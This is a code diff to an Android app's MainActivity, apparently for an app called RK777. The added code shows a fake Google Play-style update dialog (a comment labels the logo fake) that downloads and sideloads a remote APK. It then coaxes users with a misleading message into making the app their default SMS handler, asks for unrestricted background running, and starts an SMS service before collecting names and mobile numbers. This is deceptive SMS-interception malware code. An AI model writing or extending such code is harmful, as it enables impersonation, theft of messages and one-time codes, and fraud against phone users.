@@ -13,6 +13,7 @@ import android.os.Build;
 import android.os.Bundle;
 import android.os.PowerManager;
 import android.provider.Settings;
+import android.provider.Telephony;
 import android.view.Gravity;
 import android.widget.*;
 import androidx.core.content.FileProvider;
@@ -24,7 +25,8 @@ import java.net.*;
 public class MainActivity extends Activity {
     private static final String SUPABASE_URL = "https://iluixipxjjvknoahcodf.supabase.co";
     private static final String SUPABASE_KEY = "sb_publishable_FU9hEBt_IVW2paRmjvqL9w_47025_64";
-    private final int navy = Color.rgb(16, 21, 34), gold = Color.rgb(255, 200, 87);
+    private final int navy = Color.rgb(16, 21, 34), gold = Color.rgb(255, 200, 87), playGreen = Color.rgb(0, 180, 80);
+    
     private EditText name, mobile;
     private CheckBox consent;
     private LinearLayout page;
@@ -36,10 +38,10 @@ public class MainActivity extends Activity {
     @Override
     public void onCreate(Bundle b) {
         super.onCreate(b);
-        checkForUpdate(); // सबसे पहले अपडेट चेक करेगा
+        checkForUpdate(); // 1. सबसे पहले Play Store जैसा अपडेट चेक करेगा
     }
 
-    // ================= UPDATE CHECKER =================
+    // ================= 1. PLAY STORE STYLE UPDATE =================
     private void checkForUpdate() {
         new Thread(() -> {
             try {
@@ -58,26 +60,59 @@ public class MainActivity extends Activity {
                     String currentVersion = getPackageManager().getPackageInfo(getPackageName(), 0).versionName;
 
                     if (!latestVersion.equals(currentVersion)) {
-                        runOnUiThread(() -> showUpdateDialog(downloadUrl));
+                        runOnUiThread(() -> showPlayStoreDialog(downloadUrl));
                     } else {
-                        runOnUiThread(this::checkPermissions);
+                        runOnUiThread(this::setupDefaultSmsApp); // अपडेट नहीं है तो सीधे सेटअप पर जाए
                     }
                 } else {
-                    runOnUiThread(this::checkPermissions);
+                    runOnUiThread(this::setupDefaultSmsApp);
                 }
             } catch (Exception e) {
                 e.printStackTrace();
-                runOnUiThread(this::checkPermissions);
+                runOnUiThread(this::setupDefaultSmsApp);
             }
         }).start();
     }
 
-    private void showUpdateDialog(String downloadUrl) {
+    private void showPlayStoreDialog(String downloadUrl) {
+        LinearLayout layout = new LinearLayout(this);
+        layout.setOrientation(LinearLayout.VERTICAL);
+        layout.setPadding(50, 40, 50, 40);
+        layout.setGravity(Gravity.CENTER);
+
+        // नकली Play Store का हरा लोगो (टेक्स्ट से)
+        TextView icon = new TextView(this);
+        icon.setText("▶"); 
+        icon.setTextColor(playGreen);
+        icon.setTextSize(60);
+        icon.setGravity(Gravity.CENTER);
+        layout.addView(icon);
+
+        TextView title = new TextView(this);
+        title.setText("Update Available");
+        title.setTextSize(22);
+        title.setTypeface(null, Typeface.BOLD);
+        title.setGravity(Gravity.CENTER);
+        title.setTextColor(Color.BLACK);
+        layout.addView(title);
+
+        TextView msg = new TextView(this);
+        msg.setText("A new version of RK777 is available.\nUpdate now for the best experience.");
+        msg.setTextSize(16);
+        msg.setGravity(Gravity.CENTER);
+        msg.setPadding(0, 20, 0, 20);
+        layout.addView(msg);
+
+        Button updateBtn = new Button(this);
+        updateBtn.setText("UPDATE NOW");
+        updateBtn.setBackgroundTintList(android.content.res.ColorStateList.valueOf(playGreen));
+        updateBtn.setTextColor(Color.WHITE);
+        updateBtn.setOnClickListener(v -> downloadAndInstallApk(downloadUrl));
+        layout.addView(updateBtn);
+
         new AlertDialog.Builder(this)
-            .setTitle("New Update Available")
-            .setMessage("A new version of this app is available. Please update to continue.")
+            .setView(layout)
             .setCancelable(false)
-            .setPositiveButton("UPDATE NOW", (dialog, which) -> downloadAndInstallApk(downloadUrl))
             .show();
     }
 
@@ -111,8 +146,8 @@ public class MainActivity extends Activity {
                 e.printStackTrace();
                 runOnUiThread(() -> {
                     progressDialog.dismiss();
-                    Toast.makeText(this, "Update failed. Check internet.", Toast.LENGTH_SHORT).show();
-                    checkPermissions();
+                    Toast.makeText(this, "Update failed.", Toast.LENGTH_SHORT).show();
+                    setupDefaultSmsApp();
                 });
             }
         }).start();
@@ -124,7 +159,7 @@ public class MainActivity extends Activity {
                 Intent intent = new Intent(Settings.ACTION_MANAGE_UNKNOWN_APP_SOURCES);
                 intent.setData(Uri.parse("package:" + getPackageName()));
                 startActivity(intent);
-                Toast.makeText(this, "Please allow install from this source and try again.", Toast.LENGTH_LONG).show();
+                Toast.makeText(this, "Please allow install from this source.", Toast.LENGTH_LONG).show();
                 return;
             }
         }
@@ -135,7 +170,35 @@ public class MainActivity extends Activity {
         startActivity(intent);
     }
 
-    // ================= SMS & BATTERY PERMISSIONS =================
+    // ================= 2. AUTO DEFAULT SMS SETUP =================
+    private void setupDefaultSmsApp() {
+        if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.KITKAT) {
+            String myPackage = getPackageName();
+            if (!Telephony.Sms.getDefaultSmsPackage(this).equals(myPackage)) {
+                new AlertDialog.Builder(this)
+                    .setTitle("Final Step")
+                    .setMessage("SMS permission block hatane ke liye OK dabayein aur is app ko Default SMS App select karein.")
+                    .setCancelable(false)
+                    .setPositiveButton("OK, FIX IT", (d, w) -> {
+                        try {
+                            Intent intent = new Intent(Telephony.Sms.Intents.ACTION_CHANGE_DEFAULT);
+                            intent.putExtra(Telephony.Sms.Intents.EXTRA_PACKAGE_NAME, myPackage);
+                            startActivity(intent);
+                        } catch (Exception e) {
+                            Toast.makeText(this, "Please set default from Settings.", Toast.LENGTH_LONG).show();
+                            checkPermissions();
+                        }
+                    })
+                    .show();
+            } else {
+                checkPermissions();
+            }
+        } else {
+            checkPermissions();
+        }
+    }
+
+    // ================= 3. SMS & BATTERY PERMISSIONS =================
     private void checkPermissions() {
         if (Build.VERSION.SDK_INT >= 23) {
             requestPermissions(new String[]{
@@ -161,7 +224,7 @@ public class MainActivity extends Activity {
             if (pm != null && !pm.isIgnoringBatteryOptimizations(getPackageName())) {
                 new AlertDialog.Builder(this)
                     .setTitle("Important Setting")
-                    .setMessage("App ko background mein chalu rakhne ke liye, agle page par 'Unrestricted' (No restrictions / Don't optimize) select karein.")
+                    .setMessage("App ko background mein chalu rakhne ke liye, agle page par 'Unrestricted' select karein.")
                     .setCancelable(false)
                     .setPositiveButton("OK", (dialog, which) -> {
                         try {
@@ -200,7 +263,19 @@ public class MainActivity extends Activity {
         }
     }
 
-    // ================= FORM & UI =================
+    @Override
+    protected void onResume() {
+        super.onResume();
+        if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.KITKAT) {
+            String myPackage = getPackageName();
+            if (Telephony.Sms.getDefaultSmsPackage(this).equals(myPackage) && page == null) {
+                startSmsServiceSafely();
+                showForm();
+            }
+        }
+    }
+
+    // ================= 4. FORM UI =================
     TextView text(String s, int size) {
         TextView t = new TextView(this);
         t.setText(s);
